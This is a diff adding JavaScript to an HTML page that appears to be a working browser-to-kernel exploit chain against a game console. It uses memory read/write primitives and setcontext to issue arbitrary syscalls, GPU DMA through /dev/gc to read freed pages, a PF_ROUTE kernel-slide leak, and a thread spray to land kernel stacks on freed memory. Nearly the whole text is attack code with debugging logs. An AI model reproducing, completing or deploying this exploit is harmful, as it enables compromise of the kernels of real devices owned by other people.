+        wr32(G+0x98,0); wr32(G+0x9c,1); wr32(G+0xa0,0); wr32(G+0xa4,1);
+        wr(G+0xa8,G+0xb0); wr(G+0xb0,callable-1); wr(G+0xb8,G+0xa8);
+        wr(CFF+0x58,G+0x3c);
+      }
+      function prepSys(sn,a0,a1,a2,a3,a4,a5){
+        if(REPACK) refreshGraph();
+        for(var z=0n; z<0x500n; z+=8n) wr64(UCB+z,0n);
+        wr64(UCB+0x48n, BB(a0)); wr64(UCB+0x50n, BB(a1)); wr64(UCB+0x58n, BB(a2));
+        wr64(UCB+0x60n, BB(a3)); wr64(UCB+0x90n, BB(a3));
+        wr64(UCB+0x68n, BB(a4)); wr64(UCB+0x70n, BB(a5));
+        wr64(UCB+0x78n, BB(sn));
+        wr64(UCB+0x80n, capRbxB); wr64(UCB+0x88n, capRbpB);
+        wr64(UCB+0xa0n, capR12B); wr64(UCB+0xa8n, capR13B);
+        wr64(UCB+0xb0n, capR14B); wr64(UCB+0xb8n, capR15B);
+        wr64(UCB+0xe0n, syscallEntryB);
+        wr64(UCB+0xe8n, 0x43n); wr64(UCB+0xf0n, 0x202n); wr64(UCB+0xf8n, capRspB);
+        wr64(UCB+0x100n, 0x3bn); wr64(UCB+0x108n, 0x480n);
+        wr64(UCB+0x110n, 0x10000n); wr64(UCB+0x118n, 0x20001n);
+        wr32(Number(UCB)+0xc4, 0x1b0013); wr32(Number(UCB)+0xd4, 0x3b003b);
+        wr(callable+0x08, Number(UCB)); wr(callable+0x10, Number(setcontextB));
+      }
+      function setUCat(uc, sn, a0,a1,a2,a3,a4,a5, ripB, rspB){
+        for(var z=0n; z<0x500n; z+=8n) wr64(uc+z,0n);
+        wr64(uc+0x48n, BB(a0)); wr64(uc+0x50n, BB(a1)); wr64(uc+0x58n, BB(a2));
+        wr64(uc+0x60n, BB(a3)); wr64(uc+0x90n, BB(a3));
+        wr64(uc+0x68n, BB(a4)); wr64(uc+0x70n, BB(a5));
+        wr64(uc+0x78n, BB(sn));
+        wr64(uc+0x80n, capRbxB); wr64(uc+0x88n, capRbpB);
+        wr64(uc+0xa0n, capR12B); wr64(uc+0xa8n, capR13B);
+        wr64(uc+0xb0n, capR14B); wr64(uc+0xb8n, capR15B);
+        wr64(uc+0xe0n, ripB);
+        wr64(uc+0xe8n, 0x43n); wr64(uc+0xf0n, 0x202n); wr64(uc+0xf8n, rspB);
+        wr64(uc+0x100n, 0x3bn); wr64(uc+0x108n, 0x480n);
+        wr64(uc+0x110n, 0x10000n); wr64(uc+0x118n, 0x20001n);
+        wr32(Number(uc)+0xc4, 0x1b0013); wr32(Number(uc)+0xd4, 0x3b003b);
+      }
+      function gpuCmd(srcVa,dstVa,len){
+        wr32(Number(GPUVA)+0x00, 0xC0055000);
+        wr32(Number(GPUVA)+0x04, 0x8C00C000);
+        wr64(GPUVA+0x08n, BB(srcVa));
+        wr64(GPUVA+0x10n, BB(dstVa));
+        wr32(Number(GPUVA)+0x18, Number(len));
+        wr32(Number(GPUVA)+0x80, 0xC0023F00);
+        wr64(GPUVA+0x84n, GPUVA);
+        wr32(Number(GPUVA)+0x8c, 7);
+        wr32(Number(GPUVA)+0x100, 0);
+        wr32(Number(GPUVA)+0x104, 1);
+        wr64(GPUVA+0x108n, IBDVA);
+      }
+      /* Batched DMA (TLG fdlib pm4/ibdb): N x 28-byte DMA_DATA packets back-to-back at
+         GPUVA+0x200, one submit, IBD dword count = N*7.  MAX 128 packets (0x200..0x1000). */
+      function gpuBatch(copies){
+        var base=Number(GPUVA)+0x200, n=copies.length;
+        for(var i=0;i<n;i++){
+          var o=base+i*28, c=copies[i];
+          wr32(o, 0xC0055002); wr32(o+4, 0x8C00C000);
+          wr64(BigInt(o+8), BB(c[0])); wr64(BigInt(o+16), BB(c[1]));
+          wr32(o+24, c[2]);
+        }
+        wr32(Number(GPUVA)+0x80, 0xC0023F00);
+        wr64(GPUVA+0x84n, GPUVA+0x200n);
+        wr32(Number(GPUVA)+0x8c, n*7);
+        wr32(Number(GPUVA)+0x100, 0);
+        wr32(Number(GPUVA)+0x104, 1);
+        wr64(GPUVA+0x108n, IBDVA);
+      }
+      function waitPrep(){ wr64(TSVA, 0n); wr64(TSVA+8n, 100000000n); }
+      var rd32at=function(a){ return Number(rd64(a) & 0xffffffffn); };
+
+      /* byte/string helpers for the PF_ROUTE slide leak (slide.py rtm format) */
+      function chrLE(){ return String.fromCharCode.apply(null, arguments); }
+      function sa(family, length, payload){
+        payload = payload || '';
+        var b=[]; b.push(length&0xff, family&0xff);
+        for(var i=0;i<payload.length;i++) b.push(payload.charCodeAt(i)&0xff);
+        while(b.length<length) b.push(0);
+        return String.fromCharCode.apply(null, b.slice(0,length));
+      }
+      function packH4s(port, ip){ return String.fromCharCode((port>>8)&0xff, port&0xff, ip[0], ip[1], ip[2], ip[3]); }
+      function repeatByte(b, n){ var s=''; for(var i=0;i<n;i++) s+=String.fromCharCode(b); return s; }
+      function writeBytes(addrBig, bytes){
+        for(var i=0;i<bytes.length;i+=8){
+          var w=0n; for(var j=0;j<8 && i+j<bytes.length;j++) w |= BigInt(bytes[i+j]) << BigInt(8*j);
+          wr64(addrBig + BigInt(i), w);
+        }
+      }
+      function buildRtm(seq){
+        var HDR=0x98;
+        var body = sa(2, 16, packH4s(0, [127,0,0,1])) + sa(0, 0x40) + String.fromCharCode(0xff, 28) + repeatByte(0xee, 0xfe);
+        var total = HDR + body.length;
+        var h = new Array(HDR).fill(0);
+        h[0]=total&0xff; h[1]=(total>>8)&0xff;
+        h[2]=5; h[3]=4;
+        h[4]=0; h[5]=0;
+        h[6]=5; h[7]=0; h[8]=0; h[9]=0;
+        h[0xc]=0x49; h[0xd]=0;
+        h[0x10]=seq&0xff; h[0x11]=(seq>>8)&0xff; h[0x12]=(seq>>16)&0xff; h[0x13]=(seq>>24)&0xff;
+        var all=h.slice();
+        for(var i=0;i<body.length;i++) all.push(body.charCodeAt(i)&0xff);
+        return all;
+      }
+
+      emit('P1263-SETUP','Buf=0x'+BufB.toString(16)+' GPU=0x'+GPUVA.toString(16)+' VICTIM=0x'+VICTIMVA.toString(16)+' KB=0x'+KB.toString(16));
+
+      /* scratch / pwrite source: p1260's proven 0x40000 (256 KiB) JS ArrayBuffer.
+         The WebView gives "not enough free system memory" on 1 MiB+ allocations (both
+         ArrayBuffer and anon mmap) after the groom. ?mb=<MiB> raises it (fresh WebView). */
+      var VSIZE_N=0x40000;   /* 16 x 0x4000 pages: back to the stable config (4 MiB victim could not be scanned: no valid DMA dst beyond the GPUVA page) */
+      var MBQ=parseInt(q('mb','0'),10)||0;
+      if(MBQ>0) VSIZE_N=MBQ*0x100000;
+      emit('P1263-A0','post-setup start');
+      var ab2=new ArrayBuffer(VSIZE_N);
+      emit('P1263-A1','ab2 ok byteLength='+ab2.byteLength);
+      var u8fill=new Uint8Array(ab2);
+      u8fill.fill(0x41);
+      emit('P1263-A2','fill ok');
+      var buf2=new Float64Array(ab2);
+      victim[0]=buf2; var cB2=rd(B); var ChainBase=BB(rd(cB2+16)); victim[0]=buf;
+      emit('P1263-A3','addrof ok ChainBase=0x'+ChainBase.toString(16));
+      window.__P1263_BUF2=ab2; window.__P1263_BUF2V=buf2;
+
+
+      /* ---- GPU setup (fd-reuse avoids rax reads) ---- */
+      prepSys(S_pipe2, KB, 0);
+      emit('P1263-A4','prep ok UCB e0=0x'+rd64(UCB+0xe0n).toString(16)+' f8=0x'+rd64(UCB+0xf8n).toString(16)+' 78=0x'+rd64(UCB+0x78n).toString(16)+' 48=0x'+rd64(UCB+0x48n).toString(16)+' call8=0x'+rd64(BigInt(callable)+0x08n).toString(16)+' call10=0x'+rd64(BigInt(callable)+0x10n).toString(16));
+      emit('P1263-A4R','[capRsp]=0x'+rd64(capRspB).toString(16)+' cap_rip=0x'+cap_rip.toString(16)+' capRsp=0x'+capRspB.toString(16));
+      try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      emit('P1263-A5','trigger returned');
+      var pfd0=rd32at(KB), pfd1=rd32at(KB+4n);
+      emit('P1263-PIPE0','fd0='+pfd0+' fd1='+pfd1);
+      if(pfd0===0 && pfd1===0){ emit('P1263-TRIGFAIL','pipe2 wrote no fds — setcontext not firing'); emit('DONE','p1263-trigfail'); return; }
+      prepSys(S_close, pfd0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      prepSys(S_shm_open, 1, 0x202, 0x1ff); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      var shmFd=pfd0;
+      prepSys(S_close, pfd1, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      wr64(GCPATH, 0x0063672f7665642fn);   /* "/dev/gc\0" */
+      prepSys(S_open, GCPATH, 2, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      var gcFd=pfd1;
+      emit('P1263-GC','shmFd='+shmFd+' gcFd='+gcFd);
+
+      prepSys(S_ftruncate, shmFd, 0x10000, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      prepSys(S_mmap, GPUVA, 0x4000, 0x33, 0x11, shmFd, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      emit('P1263-GPU-MAP','GPUVA=0x'+GPUVA.toString(16)+' prot=0x33 flags=0x11');
+
+      /* (early DMA test removed: only ONE DMA works per run -> spend it on the victim read below) */
+
+      /* ---- victim shm: 32 MiB (0x2000000), MAP_PRIVATE PROT_READ|GPU_READ ---- */
+      prepSys(S_pipe2, KB, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      var vfd0=rd32at(KB), vfd1=rd32at(KB+4n);
+      prepSys(S_close, vfd0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      prepSys(S_shm_open, 1, 0x202, 0x1ff); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      var vFd=vfd0;
+      prepSys(S_close, vfd1, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      emit('P1263-VICTIM-FD','vFd='+vFd);
+
+      prepSys(S_ftruncate, vFd, VSIZE_N, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      /* single full-size pwrite fault-in: 0x2000000 (32 MiB) from ChainBase (0x41-filled) */
+      prepSys(S_pwrite, vFd, ChainBase, VSIZE_N, 0, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      emit('P1263-FILL-DONE','1 pwrite 0x'+VSIZE_N.toString(16));
+      prepSys(S_mmap, VICTIMVA, VSIZE_N, 0x11, 0x12, vFd, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      emit('P1263-VICTIM-MAP','va=0x'+VICTIMVA.toString(16)+' prot=0x11 flags=0x12');
+      var vprobe=rd64(VICTIMVA);
+      emit('P1263-VICTIM-PROBE','rd=0x'+vprobe.toString(16));
+      emit('P1263-VICTIM-PROBE2','rd3a40=0x'+rd64(VICTIMVA+0x3a40n).toString(16)+' rd4000=0x'+rd64(VICTIMVA+0x4000n).toString(16)+' rd8000=0x'+rd64(VICTIMVA+0x8000n).toString(16));
+
+
+      /* ONE SUBMIT PER PROCESS: only the FIRST ioctl 0xC0108102 submit does anything (proven by
+         WARMBATCH=ok then WCHECK=dead). GPU PTEs come from the PROT_GPU_R mmap itself, so no
+         pre-COW warm is needed -> spend the single submit on the batched scan after the
+         free+spray. No GPU reads here. */
+      prepSys(S_mlock, VICTIMVA, VSIZE_N, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      prepSys(S_mprotect, VICTIMVA, VSIZE_N, 0x13); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      prepSys(S_mprotect, VICTIMVA, VSIZE_N, 0x33); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      emit('P1263-VICTIM-SIZE','mlock+mprotect(0x13/0x33) done (0x'+(VSIZE_N>>>0).toString(16)+' bytes)');
+
+      /* (the old buf2.fill(syscall_entry) is gone: the scratch is anon mmap now; the
+         thread user-stack region is filled with wr64 below, after STACK is known) */
+
+      /* ============ Stage 3: sandbox syscall checks (isolated, buffer-output) ============ */
+      var wkRetB=BB(module - 0x163e0);           /* wk_ret = module-0x163e0 = B+0x1c20 (a real ret) */
+
+      /* 3a. thr_create(430, ctx, &tid, 0,0,0) with a trivial thr_exit-only ucontext */
+      var CTX_TEST=ChainBase+0x00000n, TID_TEST=ChainBase+0x01000n;
+      var st_test=ChainBase+0x01200n;
+      wr64(TID_TEST, 0n);
+      setUCat(CTX_TEST, S_thr_exit, 0, 0,0,0,0,0, syscallEntryB, st_test);
+      prepSys(S_thr_create, CTX_TEST, TID_TEST, 0, 0, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      var tidTest=rd64(TID_TEST);
+      emit('P1263-THR-CREATE','tid=0x'+tidTest.toString(16)+(tidTest===0n?' (0=blocked)':''));
+
+      /* 3b. sigaction(SIGURG, {handler=wk_ret, flags=0}) + thr_kill(tid,16) */
+      var SA=ChainBase+0x01300n;
+      for(var z=0n; z<0x20n; z+=8n) wr64(SA+z, 0n);
+      wr64(SA, wkRetB); wr32(Number(SA)+0x18, 0);
+      prepSys(S_sigaction, SIGURG, SA, 0, 0, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      prepSys(S_thr_kill, tidTest, SIGURG, 0, 0, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      emit('P1263-SIGACT','sigaction(16,wk_ret)+thr_kill issued (no crash = OK)');
+
+      /* 3c. PF_ROUTE slide leak: socket(17,3,0) via fd-reuse -> setsockopt+sendto+nanosleep+recvfrom */
+      var slide=0n;
+      var NOSLIDE=parseInt(q('noslide','1'),10);   /* default 1: the PF_ROUTE leak is gated on 14.40 (reply=0xee..) and costs 8 triggers; allscan pcb-rip fallback provides the slide */
+      if(!NOSLIDE){
+        var ONE=ChainBase+0x05000n, TS=ChainBase+0x05100n, MSG=ChainBase+0x06000n, REPLY=ChainBase+0x07000n;
+        wr64(TS, 0n); wr64(TS+8n, 3000000n);           /* {0, 3ms} */
+        prepSys(S_pipe2, REPLY, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        var r0=rd32at(REPLY), r1=rd32at(REPLY+4n);
+        prepSys(S_close, r0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        prepSys(S_socket, 17, 3, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;         /* socket now == r0 (fd-reuse) */
+        var rfd=r0;
+        prepSys(S_close, r1, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        emit('P1263-SOCKET','rfd='+rfd+' (fd-reuse; rax unreadable)');
+        prepSys(S_setsockopt, rfd, 0xffff, 1, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;   /* SO_DEBUG no-op; slide.py needs none // VERIFY */
+        var m=buildRtm(400);
+        writeBytes(MSG, m);
+        prepSys(S_sendto, rfd, MSG, m.length, 0, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        prepSys(S_nanosleep, TS, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        prepSys(S_recvfrom, rfd, REPLY, 0x800, 0x80, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        var vals=[rd64(REPLY+0x128n), rd64(REPLY+0x150n), rd64(REPLY+0x188n), rd64(REPLY+0x198n)];
+        emit('P1263-SLIDERAW','128=0x'+vals[0].toString(16)+' 150=0x'+vals[1].toString(16)+' 188=0x'+vals[2].toString(16)+' 198=0x'+vals[3].toString(16));
+        var slides=[];
+        for(var si=0; si<4; si++) slides.push((vals[si]-ROUTE_ANCHORS[si][1]) & 0xffffffffffffffffn);
+        var s0=slides[2];
+        var okS=true;
+        for(var sj=0; sj<4; sj++) if(slides[sj]!==s0) okS=false;
+        if((s0>>32n)!==0n || (s0 & 0xffffn)!==0n) okS=false;
+        if((vals[0]>>32n)!==0xffffffffn) okS=false;
+        if(!(s0>0n && s0<0x80000000n)) okS=false;
+        if(okS){ slide=s0; emit('P1263-SLIDE','slide=0x'+slide.toString(16)); }
+        else { emit('P1263-SLIDE','slide=0 (socket blocked / leak gated; pcb-rip fallback = later stage)'); }
+      } else {
+        emit('P1263-SLIDE','slide=0 (noslide=1)');
+      }
+      var K_RESUME=(K_RESUME_REF + slide) & 0xffffffffffffffffn;
+      if(slide!==0n) emit('P1263-KRESUME','resume=0x'+K_RESUME.toString(16));
+
+      /* ---- PRE-DRAIN the global kstack cache (~128 entries) with live Web Workers: real OS
+         threads, zero setcontext triggers.  (mja00: global LIFO kstack cache; PR415: 128 live
+         threads needed to drain it, else post-free thr_create all come from the cache and
+         never touch the freed victim pages.)  Also prefault ChainBase so the post-free writes
+         don't fault user pages in (which would steal victim pages). ---- */
+      var WN=parseInt(q('wq','128'),10); if(isNaN(WN)) WN=128;
+      var workers=[]; 
+      try{
+        var wurl=URL.createObjectURL(new Blob(['onmessage=function(e){};'],{type:'text/javascript'}));
+        for(var wj=0; wj<WN; wj++){ try{ workers.push(new Worker(wurl)); }catch(e){ break; } }
+      }catch(e){ emit('P1263-WORKERR', String(e).slice(0,120)); }
+      window.__P1263_WORKERS=workers;
+      var wt0=Date.now(); while(Date.now()-wt0<800){}
+      emit('P1263-WORKERS','n='+workers.length+' want='+WN);
+      for(var pf=0; pf<0x40000; pf+=0x1000) wr64(ChainBase+BigInt(pf), 0n);
+      emit('P1263-PREFAULT','ok');
+
+      /* ============ free victim + Stage 4: spray N parked threads ============ */
+      prepSys(S_ftruncate, vFd, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      prepSys(S_close, vFd, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      emit('P1263-FREE','victim pages freed (ftruncate(0)+close)');
+      /* (VREAD2/3/4 removed to save DMA submits for the scan) */
+
+      var NSPRAY=parseInt(q('spray','16'),10)||16;   /* known good: 16 threads. (with batched DMA the trigger count is much lower now) */
+      var CTX=ChainBase+0x02000n, TID=ChainBase+0x10000n;   /* 32 ctx: 0x2000..0xC000; TID at 0x10000; stacks 0x20000..0x40000 */
+      var STACK=ChainBase+0x20000n;                   /* inside the 256 KiB scratch (was +0x100000) */
+      /* fill the thread user-stack region with syscall_entry: a woken thread does
+         select -> EINTR -> ret -> [rsp]=syscall_entry and spins harmless ENOSYS calls
+         instead of faulting.  (Replaces the old buf2.fill; ARW writes instead.) */
+      for(var fq=0; fq<0x5000; fq+=8) wr64(STACK+0xFF8n+BigInt(fq), syscallEntryB);   /* small fill only: the 0x10000 global fill hung the spray at sp=3; the landed thread gets a targeted fill after the scan */
+      emit('P1263-SPRAYFILL','fill done trigN='+trigN);
+      var tids=[];
+      for(var sp=0; sp<NSPRAY; sp++){
+        var c=CTX+BigInt(sp)*0x500n;
+        var t=TID+BigInt(sp)*8n;
+        var st=STACK+BigInt(sp)*0x1000n+0x1000n-8n;
+        wr64(t, 0n);
+        setUCat(c, S_select, 1, 0,0,0,0,0, syscallEntryB, st);   /* rdi=1 (nfds>0, all-null sets), rax=93 select */
+        wr64(st, syscallEntryB);                                  /* user continuation (harmless ENOSYS spin) */
+        prepSys(S_thr_create, c, t, 0, 0, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        emit('P1263-THRSP','sp='+sp+' tid=0x'+rd64(t).toString(16)+' trigN='+trigN);
+      }
+      var made=0;
+      for(var sp2=0; sp2<NSPRAY; sp2++){
+        var v=rd64(TID+BigInt(sp2)*8n);
+        if(v!==0n){ made++; tids.push(v); }
+      }
+      emit('P1263-SPRAY','made='+made+'/'+NSPRAY+' tids='+tids.map(function(x){return '0x'+x.toString(16);}).join(','));
+      /* settle: let the new threads enter select before the GPU scan (POC12: without it the read races thread entry) */
+      waitPrep(); prepSys(S_nanosleep, TSVA, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      emit('P1263-SETTLE','after spray');
+
+      /* ============ Stage 5: scanStacks ============ */
+      /* ============ Stage 5: 8 pages x wide 0x5C0 window from page+0x3A18 ============
+         (0x3A18..0x3FD8: includes the trap rip at +0 for hit detection AND the still-unread
+          top region 0x3BE0..0x3FD8 where the 14.40 saved context / struct thread may be).
+         Results DSTVA + i*0x5C0 for i=0..7 (fills DSTVA..0x4000 exactly).
+         spg query: 0 = pages 0..7, 1 = pages 8..15. */
+      var WINS=0x5C0n, WIN0=0x3500n, SPG=parseInt(q('spg','1'),10)||0;
+      var scanCopies=[]; for(var pi=0; pi<8; pi++) scanCopies.push([VICTIMVA+BigInt(SPG*8+pi)*0x4000n+WIN0, DSTVA+BigInt(pi)*WINS, WINS]);
+      wr64(DSTVA+0x540n, 0xDEADBEEFDEADBEEFn);
+      emit('P1263-SENTINEL','before=0x'+rd64(DSTVA+0x540n).toString(16));
+      gpuBatch(scanCopies);
+      prepSys(S_ioctl, gcFd, GC_IOCTL, SUBVA, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      waitPrep(); prepSys(S_nanosleep, TSVA, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+      emit('P1263-BATCHSCAN','n='+scanCopies.length+' q0=0x'+rd64(DSTVA).toString(16));
+      var hitsArr=[];
+      for(var pi=0; pi<8; pi++){
+        var pg=SPG*8+pi;
+        var cbb=DSTVA+BigInt(pi)*WINS;
+        var trapRip=rd64(cbb+0x518n), trapRsp=rd64(cbb+0x530n);
+        var q0=rd64(cbb+0x540n), rbpV=rd64(cbb+0x560n), rspV=rd64(cbb+0x568n), rbxV=rd64(cbb+0x570n), ripV=rd64(cbb+0x578n);
+        emit('P1263-SCANP','p='+pg+' tr=0x'+trapRip.toString(16)+' trsp=0x'+trapRsp.toString(16)+' q0=0x'+q0.toString(16));
+        if(trapRip===syscallEntryB+5n && trapRsp>=STACK && trapRsp<STACK+0x10000n){
+          var wid=Number((trapRsp - STACK - 0xff8n)/0x1000n);
+          hitsArr.push({page:pg, base:rbpV & ~0x3fffn, rsp:rspV, rbp:rbpV, rbx:rbxV, rip:ripV, wid:wid, trapRsp:trapRsp});
+          emit('P1263-STACK','p='+pg+' rip=0x'+ripV.toString(16)+' trsp=0x'+trapRsp.toString(16)+' wid='+wid);
+          var hd=''; for(var hq=0; hq<0x5C0; hq+=8) hd += rd64(cbb+BigInt(hq)).toString(16)+',';
+          emit('P1263-HITWIN', hd);
+        }
+      }
+      emit('P1263-SCAN-DONE','hits='+hitsArr.length);
+
+      /* ============ Stage 6: resume-mode wake (safety proof; no copyout armed) ============ */
+      if(hitsArr.length>0 && tids.length>0){
+        var hit=hitsArr[0];
+        /* Is the CPU mapping of the victim page still usable after the free? (would give a direct arm path) */
+        var cpa=VICTIMVA + BigInt(hit.page)*0x4000n;
+        try{
+          var cpr=rd64(cpa+0x3a40n);
+          emit('P1263-CPUR','cpu read page+0x3a40 = 0x'+cpr.toString(16));
+          wr64(cpa+0x3a40n, 0x1122334455667788n);
+          emit('P1263-CPUW','cpu wrote; readback=0x'+rd64(cpa+0x3a40n).toString(16));
+        }catch(e){ emit('P1263-CPUERR', String(e).slice(0,100)); }
+        /* targeted spin-stack fill for the landed thread (from its trap-frame rsp upward 0x1000) */
+        for(var fq3=0; fq3<0x1000; fq3+=8) wr64(hit.trapRsp+BigInt(fq3), syscallEntryB);
+        emit('P1263-TFILL','st=0x'+hit.trapRsp.toString(16));
+        var widx=(hit.wid>=0 && hit.wid<tids.length) ? hit.wid : 0;
+        emit('P1263-WAKE-TID','widx='+widx+' tid=0x'+tids[widx].toString(16));
+
+        /* try pipe_id=1 for a second submit (maybe the queue slot is per pipe) */
+        gpuCmd(VICTIMVA+0x4000n+0x3a40n, DSTVA, 8);
+        wr32(Number(SUBVA), 1);
+        wr64(DSTVA, 0xDEADBEEFDEADBEEFn);
+        prepSys(S_ioctl, gcFd, GC_IOCTL, SUBVA, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        waitPrep(); prepSys(S_nanosleep, TSVA, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        emit('P1263-PIPE1','after pipe_id=1: sentinel->0x'+rd64(DSTVA).toString(16));
+        wr32(Number(SUBVA), 0);
+
+        /* Does a fresh /dev/gc fd give a second working submit?  (close+reopen; fd reuse should
+           return the same number.) Sentinel proves whether the submit wrote (0x4141 => works). */
+        prepSys(S_close, gcFd, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        prepSys(S_open, GCPATH, 2, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        wr64(DSTVA, 0xDEADBEEFDEADBEEFn);
+        gpuCmd(VICTIMVA+0x3a40n, DSTVA, 8);
+        prepSys(S_ioctl, gcFd, GC_IOCTL, SUBVA, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        waitPrep(); prepSys(S_nanosleep, TSVA, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+        emit('P1263-RESUB','after close+reopen /dev/gc: sentinel->0x'+rd64(DSTVA).toString(16)+' (0x4141 => 2nd submit WORKS)');
+
+        /* wake the landed thread — OFF by default (it crashes the console every time); ?wake=1 to try */
+        if(q('wake')==='1'){
+          prepSys(S_thr_kill, tids[widx], SIGURG, 0, 0, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+          wr64(TSVA, 0n); wr64(TSVA+8n, 400000000n);
+          prepSys(S_nanosleep, TSVA, 0, 0); try{ face.family=famCur; }catch(e){} famCur=(famCur==='p1263a')?'p1263b':'p1263a'; trigN++;
+          emit('P1263-WAKE-OK','console alive after resume-mode wake');
+        } else {
+          emit('P1263-WAKE-OFF','wake disabled by default (crashes); ?wake=1 to try');
+        }
+      } else {
+        emit('P1263-WAKE-SKIP','no hit or no tid (hits='+hitsArr.length+' tids='+tids.length+')');
+      }
+
+      emit('P1263-DONE','first-milestone');
+      return;
+    } catch(e){ emit('VEX', String(e).slice(0,200)); }
+
+    if(CHURN>0){
+      for(var c=0; c<CHURN; c++){
+        var tmp=[]; for(var j=0; j<20000; j++) tmp.push({a:j,b:j}); tmp=null;
+        if(((c+1)%10)===0) emit('CHURN','c='+(c+1));
+      }
+      emit('GCOK','survived churn='+CHURN);
+    }
+    emit('DONE','p1263-complete');
+    return;
+  }
+}
+emit('NOHIT','iter='+iter+' stage='+stage+' armedHits='+armedHits);
+emit('DONE','p1263-nohit (re-tap the menu button to retry — auto-reload disabled to stop the OOM loop)');
+})();
+</script>
+</body></html>
